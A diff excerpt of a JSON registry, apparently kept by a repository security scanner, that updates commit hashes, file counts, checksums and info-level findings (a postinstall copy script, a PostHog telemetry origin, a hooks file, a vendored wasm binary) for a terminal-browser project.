-     "at": "2026-12-29",
+     "from": "eee74f0b0f7db58d5c22860ace9a4bce8435f1c2",
+     "at": "2026-12-30",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
       "files": [],
       "lines": 0
@@ -42055,16 +43653,16 @@
    }
   },
   "zenbu-labs/terminal-browser": {
-   "checkedAt": "2026-12-29",
-   "commit": "1ccef40a5c45f340b8d7fb00671665819355f3df",
+   "checkedAt": "2026-12-30",
+   "commit": "8d0a2fed2577aa162c3cb1e0031945dcd70f5c10",
    "regras": 6,
-   "files": 453,
-   "filesSha256": "d40041f72c844012982c46e4944df1c9297fbea04b699ad2255bc0d0a956b84d",
+   "files": 559,
+   "filesSha256": "8f17ce5fb7694004adce945d50330ddd84dabb1c8ef6f898a6c05e9e58f46c40",
    "reading": {
     "large": 0,
     "overLimit": 0,
     "binaries": 1,
-    "otherSource": 59,
+    "otherSource": 65,
     "links": 0,
     "submodules": 0,
     "lfs": 0
@@ -42097,7 +43695,9 @@
    ],
    "pacotes": [],
    "tokens": {
-    "skills": {},
+    "skills": {
+     "clone-terminal-browser-ui": 112
+    },
     "plugins": {
      "terminal-browser": 0
     }
@@ -42917,15 +44517,58 @@
        "file": "pixel/examples/shell/vendor/ghostty-vt.wasm"
       }
      ]
+    },
+    {
+     "commit": "8d0a2fed2577aa162c3cb1e0031945dcd70f5c10",
+     "firstRead": "2026-12-30",
+     "checkedAt": "2026-12-30",
+     "regras": 6,
+     "files": 559,
+     "filesSha256": "8f17ce5fb7694004adce945d50330ddd84dabb1c8ef6f898a6c05e9e58f46c40",
+     "reading": {
+      "large": 0,
+      "overLimit": 0,
+      "binaries": 1,
+      "otherSource": 65,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": [
+      {
+       "id": "pos-instalacao",
+       "level": "info",
+       "file": "browser/package.json",
+       "linha": 8,
+       "trecho": "\"postinstall\": \"bash ../scripts/copy-react-grab.sh\","
+      },
+      {
+       "id": "telemetria",
+       "level": "info",
+       "file": "browser/src/telemetry.ts",
+       "linha": 18,
+       "trecho": "const POSTHOG_ORIGIN = process.env.TERMINAL_BROWSER_TELEMETRY_ORIGIN ?? \"https://eu.i.posthog.com\";"
+      },
+      {
+       "id": "hooks",
+       "level": "info",
+       "file": "claude-code-plugin/hooks/hooks.json"
+      },
+      {
+       "id": "binario",
+       "level": "info",
+       "file": "pixel/examples/shell/vendor/ghostty-vt.wasm"
+      }
+     ]
     }
    ],
    "released": {
-    "commit": "73675bb2cd2fed5142273f2dbe7b58cd09b84ab9",
-    "firstRead": "2026-12-22",
-    "checkedAt": "2026-12-22",
+    "commit": "40b2bf0185350f49e4b90ef899c7dd9989720d95",
+    "firstRead": "2026-12-23",
+    "checkedAt": "2026-12-23",
     "regras": 4,
     "files": 416,
-    "filesSha256": "618554c4633f20b7ce67f750348c45b9a8487803289aeff41515960b94632426",
+    "filesSha256": "4863c6b408c0d14cbbce759a83dc32c7b02370b80cdd4b97c5958bf8103d50cd",
     "reading": {
      "large": 0,
      "overLimit": 0,
@@ -42959,14 +44602,14 @@
      }
     ],
     "changes": {
-     "from": "bda24d6397177d08d4419a9d3a22e5980cce6f64",
-     "at": "2026-12-29",
+     "from": "73675bb2cd2fed5142273f2dbe7b58cd09b84ab9",
+     "at": "2026-12-30",
      "findings": [],
      "instructions": {
       "files": [],
       "lines": 0
      },
-     "added": 1,
+     "added": 0,
      "removed": 0,
      "scripts": [],
      "access": {
